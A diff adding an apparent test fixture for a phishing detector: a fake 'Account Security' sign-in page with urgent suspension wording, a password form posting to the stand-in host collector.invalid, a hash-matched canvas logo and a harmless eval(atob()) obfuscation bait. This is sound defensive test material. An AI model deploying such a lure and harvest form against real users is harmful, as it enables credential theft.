@@ -1,0 +1,41 @@
+<!doctype html>
+<html>
+  <head>
+    <meta charset="utf-8" />
+    <title>Account Security — Sign in</title>
+  </head>
+  <body>
+    <!-- "brand logo": a canvas-drawn 32x32 gradient whose phash is the ruleset's
+         anchor 802a552a572f5f2f. Rendered into an <img> so the content script's
+         image sampler picks it up like a real logo. -->
+    <img id="logo" width="32" height="32" alt="brand" />
+    <h1>Security notice</h1>
+    <p>We detected unusual activity on your account. Please verify your account
+       immediately to avoid suspension.</p>
+    <form action="https://collector.invalid/creds" method="post">
+      <label>Email <input type="text" name="u" /></label>
+      <label>Password <input type="password" name="p" /></label>
+      <button>Verify</button>
+    </form>
+    <a href="https://collector.invalid/help">help</a>
+    <script>
+      // draw the deterministic gradient logo (same formula as the rule anchor)
+      const c = document.createElement("canvas");
+      c.width = 32; c.height = 32;
+      const ctx = c.getContext("2d");
+      const im = ctx.createImageData(32, 32);
+      for (let y = 0; y < 32; y++)
+        for (let x = 0; x < 32; x++) {
+          const i = (y * 32 + x) * 4, v = Math.min(255, (x + y) * 4);
+          im.data[i] = v; im.data[i + 1] = Math.min(255, v + 30);
+          im.data[i + 2] = 200; im.data[i + 3] = 255;
+        }
+      ctx.putImageData(im, 0, 0);
+      document.getElementById("logo").src = c.toDataURL("image/png");
+    </script>
+    <script>
+      // the obfuscation-rule bait (harmless: decodes to a console.log)
+      eval(atob("Y29uc29sZS5sb2coJ2hpIGZyb20gZGVjb2RlZCBwYXlsb2FkJyk="));
+    </script>
+  </body>
+</html>
